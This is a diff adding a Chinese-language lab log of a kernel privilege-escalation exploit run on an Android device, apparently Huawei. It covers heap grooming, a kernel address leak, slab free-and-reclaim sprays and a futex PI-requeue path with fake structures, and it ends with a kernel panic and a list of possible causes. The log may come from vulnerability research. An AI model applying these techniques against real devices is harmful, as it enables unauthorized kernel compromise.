+  * `align: dummies=32 slabs 49->49`，`64: 49->50 (d_o3=+1)`，`96: 50->51 (d_o3=+1)`，
+    `align: OK dummies=128 slabs=52 (o3=38 o0=14) validation d_o3=+1`；
+  * `[gl] live child: start rc=0 pid=8659 (burst, gated)`；
+  * `burst: slabs 52 -> 54 (d_o3=+2 d_o0=+0) OK`（pre35+A+post36+B 全为新鲜 order-3）；
+  * A ksnitch：`full match at base 0xffffffef40000000 after 190/252`，`best=17/17
+    mm=0xfffffff0799b9500`（slot 6/36，order-3 网格）；`target child pid=8619 pre=35`；
+    hold 20s + leaker early pin (1025/1025 -> cpu2)；
+  * B ksnitch：`full match at base 0xffffffef00000000 after 189/252`，`best=21/21
+    mm=0xfffffff05a0fbf00`（网格检查通过）；`live child mm=… pid=8659`；`post=36`；
+  * `before free: total_objects=3216 slabs=268`（67 order-3 + 201 order-0）；ballast=1152；
+    seeds=16x36；`spray armed=1`；prefill 13/13；`A memfd=2500 open`；
+  * release（Fix D）：`tight spray: af_unix=4096`；`fixed window: released=70 ... drain
+    pushes=16`；
+  * **Fix C guard：`mm slabs 266 -> 265 ok=1`，`total_objects 3144 -> 3108`（-36），
+    `objects 2925 -> 2924`（-1）→ 目标 slab 确被 discard（且 total 降幅 36）**；
+  * blanket release 后 `after spray: total_objects=2640 slabs=252`；
+  * carrier 路径：`W LOCK_PI(inner)=0`、`O LOCK_PI(target)=0`、`CMP_REQUEUE_PI=-1 errno=35`、
+    `W WAIT_REQUEUE_PI=-1 e=110`、`[gl] carrier landed on tid 18422; triggering walk`
+    （GL_PREWALK_DELAY_MS=200 之后）→ **无 `sched_setattr` 返回/goal 行，主机 capture EOF**
+    （+371.957s，21:22:52）。
+- 设备侧：21:22:52 ADB 消失；21:23:38 重新枚举；新 boot_id
+  `16e7715d-089e-4423-9667-8ef41a2264fc`；`sys.boot.reason=kernel_panic,fatal_exception`；
+  `sys.resettype=abnormal:AP_S_PANIC`；`persist.sys.boot.reason.history` 首项
+  `kernel_panic,fatal_exception,1797513788`；无 `.gl-boot-once`/proof、无 gl 残余；
+  `/data/local/tmp/gl` sha 仍 `0b8cd289…`；`gl-full-r5.log` 设备侧 5171B（f2fs 最后
+  checkpoint，为 host raw 前 5171 字节前缀，不含 panic）；已 pull 到
+  `work/tmp/devpull/full-v8-r5.devicefile`。r2/r3/r4 日志保留。
+- 判读：
+  1. R4 align/burst/guard 全部按设计生效：目标 slab 为新鲜 order-3、且确实被 discard
+     （guard ok=1，-36 objects）；tight spray 4096 在 close 后立即执行。
+  2. panic 发生在首次 PI walk（probe write 的 sched_setattr 内）——即 r1 的疑似同一点，
+     但这次 reclaim/guard 已确认成立 ⇒ 需要区分：
+     (a) 页归属 miss：discard 的 order-3 块被 tight spray 之外的分配抢走（或 4096 datagram
+         的一半分配未覆盖到 S）；(b) 设备内核 walk 路径/结构与 QEMU 不同（Huawei 配置/字段），
+         fake lock/waiter/task 在设备上不满足 walk 的读取（几何/结构差异）；(c) 其它
+         device-specific（HKIP/HHEE 等）。
+  3. 按纪律：panic 后停止、不自动重试；先分析再改代码。
